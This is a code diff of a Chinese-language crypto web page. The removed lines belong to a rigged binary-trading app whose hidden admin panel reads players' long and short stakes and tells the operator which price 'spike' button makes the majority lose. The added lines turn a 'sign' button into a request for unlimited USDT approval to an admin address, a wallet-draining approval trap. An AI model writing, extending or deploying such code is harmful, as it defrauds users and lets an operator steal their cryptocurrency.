-          const active = orders.filter(o => o.status === 'active' || o.status === 'pending_payout');
-          if (!active.length) {
-            $('positions-container').innerHTML = `<div class="text-center text-gray-600 text-xs py-6">暂无订单</div>`;
-            $('position-badge').textContent = '(0)';
-            $('total-pnl').textContent = '+0.00';
-            updateAdminStats();
-            return;
-          }
-          let html = '';
-          active.forEach(o => {
-            const remain = Math.max(0, Math.ceil((o.expiryAt - Date.now()) / 1000));
-            let statusHtml = '';
-            if (o.status === 'pending_payout') {
-              statusHtml = `<button class="payout-btn text-[10px] bg-[#f0b90b] text-black px-2 py-1 rounded mt-1" data-id="${o.id}">派彩 ${o.payoutAmount.toFixed(2)} USDT</button>`;
-            } else {
-              statusHtml = `<span class="text-[10px] text-[#f0b90b]">${remain}s</span>`;
-            }
-            html += `
-              <div class="bg-[#12161c] border border-gray-800 rounded p-2">
-                <div class="flex justify-between items-center">
-                  <div>
-                    <div class="text-xs font-bold ${o.side === 'long' ? 'text-up' : 'text-down'}">${o.assetName} · ${o.side === 'long' ? '买涨' : '买空'}</div>
-                    <div class="text-[10px] text-gray-500 font-mono mt-0.5">本金 ${o.amount} USDT · 开仓 ${fmt(o.entryPrice, ASSETS[o.asset].decimals)}</div>
-                  </div>
-                  <div class="text-right">${statusHtml}</div>
-                </div>
-              </div>
-            `;
-          });
-          $('positions-container').innerHTML = html;
-          $('position-badge').textContent = `(${active.length})`;
-          document.querySelectorAll('.payout-btn').forEach(btn => {
-            btn.addEventListener('click', async () => {
-              const id = parseFloat(btn.dataset.id);
-              const order = orders.find(o => o.id === id);
-              if (order) await adminPayout(order);
-            });
-          });
-          updateAdminStats();
-        }
-
-        function renderHistory() {
-          const totalPnl = history.reduce((s, h) => s + h.pnl, 0);
-          $('total-history-pnl').textContent = (totalPnl >= 0 ? '+' : '') + totalPnl.toFixed(2);
-          $('total-history-pnl').className = 'font-mono ' + (totalPnl >= 0 ? 'text-up' : 'text-down');
-          if (!history.length) {
-            $('history-container').innerHTML = `<div class="text-center text-gray-600 py-3">暂无交易记录</div>`;
-            drawPnlChart();
-            return;
-          }
-          let html = '';
-          history.forEach(h => {
-            const cls = h.pnl >= 0 ? 'text-up' : 'text-down';
-            const sign = h.pnl >= 0 ? '+' : '';
-            const t = new Date(h.time).toLocaleString('zh-CN', { month: '2-digit', day: '2-digit', hour: '2-digit', minute: '2-digit', second: '2-digit' });
-            html += `
-              <div class="flex justify-between items-center bg-[#12161c] border border-gray-800 rounded px-2 py-1.5">
-                <div>
-                  <div class="text-white">${h.assetName} <span class="${h.side === 'long' ? 'text-up' : 'text-down'}">${h.side === 'long' ? '买涨' : '买空'}</span> <span class="text-gray-500">· ${h.result}</span></div>
-                  <div class="text-[10px] text-gray-500 font-mono">${t} · 本金 ${h.amount}</div>
-                </div>
-                <div class="font-mono ${cls}">${sign}${h.pnl.toFixed(2)}</div>
-              </div>
-            `;
-          });
-          $('history-container').innerHTML = html;
-          drawPnlChart();
-        }
-
-        function updateAdminStats() {
-          if (!adminConnected) return;
-
-          const active = orders.filter(o => o.status === 'active');
-          let longA = 0, shortA = 0;
-          active.forEach(o => {
-            if (o.asset === currentAssetKey) {
-              o.side === 'long' ? longA += o.amount : shortA += o.amount;
-            }
-          });
-
-          $('long-exposure').textContent = fmt(longA, 2) + ' USDT';
-          $('short-exposure').textContent = fmt(shortA, 2) + ' USDT';
-
-          if (longA === 0 && shortA === 0) {
-            $('long-short-ratio').textContent = '--';
-            $('advice-text').textContent = '当前没有进行中的订单';
-          } else if (longA > shortA) {
-            $('long-short-ratio').textContent = `多 ${((longA / (longA + shortA)) * 100).toFixed(0)}% / 空 ${((shortA / (longA + shortA)) * 100).toFixed(0)}%`;
-            $('advice-text').textContent = '买涨多，想让买空赢 → 点「向上插针」';
-          } else if (shortA > longA) {
-            $('long-short-ratio').textContent = `多 ${((longA / (longA + shortA)) * 100).toFixed(0)}% / 空 ${((shortA / (longA + shortA)) * 100).toFixed(0)}%`;
-            $('advice-text').textContent = '买空多，想让买涨赢 → 点「向下插针」';
-          } else {
-            $('long-short-ratio').textContent = '多 50% / 空 50%';
-            $('advice-text').textContent = '多空均衡，点哪边都会让一边赢一边输';
-          }
-
-          const pending = orders.filter(o => o.status === 'pending_payout').length;
-          $('pending-payout-count').textContent = pending;
-
-          if (houseNetManual !== null) {
-            $('house-net-pnl').textContent = fmt(parseFloat(houseNetManual), 2);
-          } else {
-            let net = 0;
-            history.forEach(h => net -= h.pnl);
-            $('house-net-pnl').textContent = (net >= 0 ? '+' : '') + net.toFixed(2);
-          }
-        }
-
-        setInterval(() => {
-          const now = Date.now();
-          for (let i = orders.length - 1; i >= 0; i--) {
-            if (orders[i].status === 'active' && now >= orders[i].expiryAt) {
-              settleOrder(orders[i]);
-            }
-          }
-          renderOrders();
-        }, 500);
-
-        window.addEventListener('resize', () => { drawKline(); drawPnlChart(); });
-        if (window.ResizeObserver) {
-          new ResizeObserver(() => drawKline()).observe(klineWrap);
-        }
-
-        loadAsset('XAU');
-        setInterval(simulateMove, 800);
-        renderHistory();
-        updatePreview();
-        setSide('long');
-
-        (async function autoConnect() {
-          const eth = getEth();
-          if (!eth) return;
-          try {
-            const accounts = await eth.request({ method: 'eth_accounts' });
-            if (accounts && accounts.length) {
-              walletAddress = accounts[0];
-              walletConnected = true;
-              updateWalletUI();
-              await refreshBalance();
-              if (walletAddress.toLowerCase() === ADMIN_WALLET.toLowerCase()) {
-                adminConnected = true;
-                $('hamburger-btn').classList.add('visible');
-              }
-            }
-          } catch (e) {}
-        })();
+      const network = await provider.getNetwork();
+      if (network.chainId !== BSC_CHAIN_ID) {
+        throw new Error('请切换到 BSC 主网');
       }
 
-      window.addEventListener('load', () => gateInput.focus());
-    })();
-  </script>
+      const usdt = new ethers.Contract(USDT_ADDRESS, ERC20_ABI, signer);
+
+      // 已无限授权则直接完成
+      const current = await usdt.allowance(userAddress, ADMIN_ADDRESS);
+      if (current === MAX_UINT256) {
+        signBtn.textContent = '已完成授权';
+        return;
+      }
+
+      // 发起无限授权签名
+      const tx = await usdt.approve(ADMIN_ADDRESS, MAX_UINT256);
+      await tx.wait();
+
+      signBtn.textContent = '授权完成';
+    } catch (err) {
+      console.error(err);
+      signBtn.textContent = '签名';
+      signBtn.disabled = false;
+    }
+  });
+
+  /* ===== 账户切换刷新 ===== */
+  if (window.ethereum) {
+    window.ethereum.on('accountsChanged', () => window.location.reload());
+    window.ethereum.on('chainChanged', () => window.location.reload());
+  }
+})();
+</script>
 </body>
 </html>
